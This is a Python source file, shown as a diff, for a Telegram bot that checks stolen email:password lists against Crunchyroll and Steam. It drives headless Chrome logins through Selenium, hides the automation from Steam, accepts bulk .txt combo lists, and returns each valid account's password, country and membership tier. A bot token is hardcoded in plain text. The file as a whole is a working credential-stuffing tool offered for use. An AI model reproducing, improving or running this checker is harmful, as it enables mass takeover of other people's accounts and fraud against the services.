@@ -1,0 +1,197 @@
+import time
+from selenium import webdriver
+from selenium.webdriver.common.by import By
+from selenium.webdriver.chrome.options import Options
+from selenium.webdriver.support.ui import WebDriverWait
+from selenium.webdriver.support import expected_conditions as EC
+from telegram import Update
+from telegram.ext import ApplicationBuilder, CommandHandler, MessageHandler, filters, ContextTypes
+
+# Token de tu bot
+TELEGRAM_TOKEN = "8283927023:AAHEhT5CpHEHXqqNJ8ZOAMBUVhWOxvUTMgk"
+
+# Variable global para modo
+checker_mode = "Crunchyroll"  # Por defecto
+
+# ==================== FUNCIONES DE VERIFICACION ====================
+
+def verificar_crunchyroll(email, password):
+    options = Options()
+    options.headless = True
+    options.add_argument("--no-sandbox")
+    options.add_argument("--disable-dev-shm-usage")
+
+    driver = webdriver.Chrome(options=options)
+    try:
+        driver.get("https://sso.crunchyroll.com/es-es/login")
+        time.sleep(3)
+
+        driver.find_element(By.NAME, "email").send_keys(email)
+        driver.find_element(By.NAME, "password").send_keys(password)
+        time.sleep(1)
+
+        login_button = driver.find_element(By.CSS_SELECTOR, "button[data-t='login-button']")
+        driver.execute_script("arguments[0].click();", login_button)
+        time.sleep(5)
+
+        if "login" in driver.current_url.lower():
+            return False, None, None
+
+        try:
+            membership_elem = driver.find_element(By.CSS_SELECTOR, "div.title-wrapper h1.heading--nKNOf")
+            membresia = membership_elem.text
+        except:
+            membresia = "Gratuita"
+
+        try:
+            pais_elem = driver.find_element(By.CSS_SELECTOR, "span.account-settings-country")
+            pais = pais_elem.text
+        except:
+            pais = "Desconocido"
+
+        return True, membresia, pais
+
+    except Exception as e:
+        print("Error Crunchyroll:", e)
+        return None, None, None
+
+    finally:
+        driver.quit()
+
+
+def verificar_steam(username, password):
+    options = Options()
+    options.headless = True
+    options.add_argument("--no-sandbox")
+    options.add_argument("--disable-dev-shm-usage")
+    options.add_argument("--disable-blink-features=AutomationControlled")
+    options.add_experimental_option("excludeSwitches", ["enable-automation"])
+    options.add_experimental_option('useAutomationExtension', False)
+
+    driver = webdriver.Chrome(options=options)
+    wait = WebDriverWait(driver, 10)
+
+    try:
+        driver.get("https://store.steampowered.com/login/")
+        
+        wait.until(EC.presence_of_element_located((By.CSS_SELECTOR, 'input[type="text"]'))).send_keys(username)
+        wait.until(EC.presence_of_element_located((By.CSS_SELECTOR, 'input[type="password"]'))).send_keys(password)
+
+        login_btn = driver.find_element(By.CSS_SELECTOR, 'button[type="submit"]')
+        driver.execute_script("arguments[0].click();", login_btn)
+        time.sleep(5)
+
+        if "login" in driver.current_url.lower():
+            return False, None
+
+        return True, "Cuenta válida"
+
+    except Exception as e:
+        print("Error Steam:", e)
+        return None, None
+
+    finally:
+        driver.quit()
+
+# ==================== COMANDOS ====================
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    await update.message.reply_text(
+        "Bienvenido al Checker Bot.\n"
+        "Envía tu cuenta en formato email:password o un archivo .txt.\n"
+        "Modo actual: {}\n".format(checker_mode) +
+        "Usa /mode {Crunchyroll/Steam} para cambiar de modo."
+    )
+
+async def mode(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global checker_mode
+    if not context.args:
+        await update.message.reply_text(f"Modo actual: {checker_mode}")
+        return
+    modo = context.args[0].capitalize()
+    if modo not in ["Crunchyroll", "Steam"]:
+        await update.message.reply_text("Modo inválido. Usa Crunchyroll o Steam.")
+        return
+    checker_mode = modo
+    await update.message.reply_text(f"✅ Modo cambiado a {checker_mode}")
+
+async def check_account_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text
+    if ":" not in text:
+        await update.message.reply_text("Formato incorrecto. Usa email:password")
+        return
+
+    user, password = text.strip().split(":", 1)
+    await update.message.reply_text(f"Verificando {user}...")
+
+    if checker_mode == "Crunchyroll":
+        result, membresia, pais = verificar_crunchyroll(user, password)
+        if result is True:
+            await update.message.reply_text(f"✔ {user}:{password} ≪ {pais} ≫ ≪ {membresia} ≫")
+        elif result is False:
+            await update.message.reply_text(f"❌ Login fallido: {user}")
+        else:
+            await update.message.reply_text(f"⚠ Error al verificar {user}")
+    else:  # Steam
+        result, status = verificar_steam(user, password)
+        if result is True:
+            await update.message.reply_text(f"✔ {user}:{password} ≪ {status} ≫")
+        elif result is False:
+            await update.message.reply_text(f"❌ Login fallido: {user}")
+        else:
+            await update.message.reply_text(f"⚠ Error al verificar {user}")
+
+async def check_account_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not update.message.document:
+        await update.message.reply_text("Por favor envía un archivo .txt con las cuentas.")
+        return
+
+    doc = update.message.document
+    if not doc.file_name.endswith(".txt"):
+        await update.message.reply_text("Solo se permiten archivos .txt")
+        return
+
+    file = await doc.get_file()
+    file_bytes = await file.download_as_bytearray()
+    file_text = file_bytes.decode("utf-8").splitlines()
+
+    await update.message.reply_text(f"Verificando {len(file_text)} cuentas...")
+
+    for line in file_text:
+        if ":" not in line:
+            await update.message.reply_text(f"Formato incorrecto: {line}")
+            continue
+        user, password = line.strip().split(":", 1)
+        await update.message.reply_text(f"Verificando {user}...")
+
+        if checker_mode == "Crunchyroll":
+            result, membresia, pais = verificar_crunchyroll(user, password)
+            if result is True:
+                await update.message.reply_text(f"✔ {user}:{password} ≪ {pais} ≫ ≪ {membresia} ≫")
+            elif result is False:
+                await update.message.reply_text(f"❌ Login fallido: {user}")
+            else:
+                await update.message.reply_text(f"⚠ Error al verificar {user}")
+        else:  # Steam
+            result, status = verificar_steam(user, password)
+            if result is True:
+                await update.message.reply_text(f"✔ {user}:{password} ≪ {status} ≫")
+            elif result is False:
+                await update.message.reply_text(f"❌ Login fallido: {user}")
+            else:
+                await update.message.reply_text(f"⚠ Error al verificar {user}")
+
+# ==================== EJECUTAR BOT ====================
+
+def main():
+    app = ApplicationBuilder().token(TELEGRAM_TOKEN).build()
+
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CommandHandler("mode", mode))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, check_account_message))
+    app.add_handler(MessageHandler(filters.Document.ALL, check_account_text))
+
+    app.run_polling()
+
+if __name__ == "__main__":
+    main()
